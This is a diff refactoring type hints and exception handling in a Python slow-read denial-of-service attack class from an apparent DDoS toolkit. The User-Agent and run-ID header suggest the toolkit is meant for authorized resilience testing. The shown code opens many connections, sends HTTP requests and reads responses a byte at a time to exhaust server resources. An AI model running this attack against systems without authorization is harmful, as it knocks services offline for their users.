@@ -4,7 +4,7 @@ import asyncio
 import socket
 import ssl
 import time
-from typing import Any, Optional
+from typing import Any
 from urllib.parse import urlsplit
 
 from attack.base import BaseAttacker
@@ -16,9 +16,9 @@ class SlowReadAttack(BaseAttacker):
 
     async def run(
         self,
-        target: str,
-        port: Optional[int] = None,
-        path: Optional[str] = None,
+        target: str = "",
+        port: int | None = None,
+        path: str | None = None,
         connections: int = 20,
         read_delay: float = 1.0,
         chunk_size: int = 1,
@@ -42,7 +42,7 @@ class SlowReadAttack(BaseAttacker):
 
         async def read_slowly() -> None:
             started = time.monotonic()
-            writer: Optional[asyncio.StreamWriter] = None
+            writer: asyncio.StreamWriter | None = None
             try:
                 reader, writer = await asyncio.open_connection(
                     host,
@@ -56,9 +56,7 @@ class SlowReadAttack(BaseAttacker):
                 request = (
                     f"GET {request_path} HTTP/1.1\r\nHost: {host}\r\n"
                     "User-Agent: ddos-toolkit-authorized-slow-read/2\r\n"
-                    "Accept: */*\r\n"
-                    + (f"X-DDoS-Run-ID: {run_id}\r\n" if run_id else "")
-                    + "Connection: close\r\n\r\n"
+                    "Accept: */*\r\n" + (f"X-DDoS-Run-ID: {run_id}\r\n" if run_id else "") + "Connection: close\r\n\r\n"
                 ).encode()
                 writer.write(request)
                 await writer.drain()
@@ -73,7 +71,7 @@ class SlowReadAttack(BaseAttacker):
                     self.session.stats.bytes_received += len(chunk)
                     await asyncio.sleep(max(0.001, read_delay))
                 self.session.stats.passed_count += 1
-            except asyncio.TimeoutError:
+            except TimeoutError:
                 self.session.stats.errors += 1
                 error_types["timeout"] = error_types.get("timeout", 0) + 1
             except (ConnectionError, OSError, ssl.SSLError) as exc:
